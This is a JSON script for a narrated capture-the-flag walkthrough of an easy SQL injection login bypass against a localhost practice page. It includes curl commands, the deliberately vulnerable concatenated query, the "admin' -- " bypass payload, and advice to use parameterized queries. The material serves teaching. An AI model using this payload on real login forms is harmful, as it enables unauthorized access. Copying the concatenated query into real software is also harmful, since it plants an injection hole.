@@ -1,0 +1,36 @@
+{
+  "name": "Login Bypass",
+  "category": "web / injection",
+  "difficulty": "Easy",
+  "voice": "en-US-AriaNeural",
+  "rate": "+6%",
+  "scenario": "A practice login page that builds its SQL query by pasting the username and password straight into a string.",
+  "steps": [
+    {
+      "title": "Recon",
+      "body": "A plain login form posts a username and password to the server.",
+      "code": "$ curl -s http://localhost:8080/\n<form action=\"/login\" method=\"post\">\n  <input name=\"username\">\n  <input name=\"password\">\n</form>\n$ curl -s -d 'username=admin&password=test' http://localhost:8080/login\nInvalid credentials."
+    },
+    {
+      "title": "The bug",
+      "body": "The query concatenates raw input, so quotes break out of the string.",
+      "code": "# server-side query, built by string concatenation\nq = \"SELECT * FROM users WHERE name='\" + user + \"' AND pass='\" + pw + \"'\"\n# sending a single quote returns a SQL syntax error, confirming injection\n$ curl -s -d \"username=admin'&password=x\" http://localhost:8080/login\nSQL error: unterminated quoted string"
+    },
+    {
+      "title": "The exploit",
+      "body": "A tautology in the username comments out the password check.",
+      "code": "$ curl -s -d \"username=admin' -- &password=<ignored>\" \\\n    http://localhost:8080/login\n# resulting query:\n# SELECT * FROM users WHERE name='admin' -- ' AND pass='<ignored>'\nWelcome, admin! flag{sql_1nj3ct10n_101}"
+    }
+  ],
+  "flag": "flag{sql_1nj3ct10n_101}",
+  "takeaway": "Never build SQL by concatenating input, use parameterized queries so data can never become code.",
+  "narration": {
+    "intro": "CTF solve of the day. Login Bypass. This is a classic S Q L injection challenge, the kind you meet in your first web CTF.",
+    "setup": "The target is a simple login page. On the server, it builds a database query by pasting your username and password directly into a string, which is exactly the mistake we are going to abuse.",
+    "step0": "First we do recon. There is a normal login form that posts a username and password. A wrong guess just gives us invalid credentials, so we look closer at how the input is handled.",
+    "step1": "Now the bug. The query glues our raw input into a S Q L string with single quotes around it. When we send a single quote in the username, the server throws a syntax error, and that error confirms our input is being treated as query code.",
+    "step2": "Time to exploit it. We send a username of admin, a single quote, then a S Q L comment, which closes the string and comments out the rest of the query, including the password check. The database happily returns the admin row.",
+    "flag": "The page logs us in as admin and hands over the flag. Flag, S Q L, one injection, one zero one.",
+    "outro": "The lesson is simple. Never build a S Q L query by concatenating user input. Use parameterized queries so that data can never turn into code."
+  }
+}
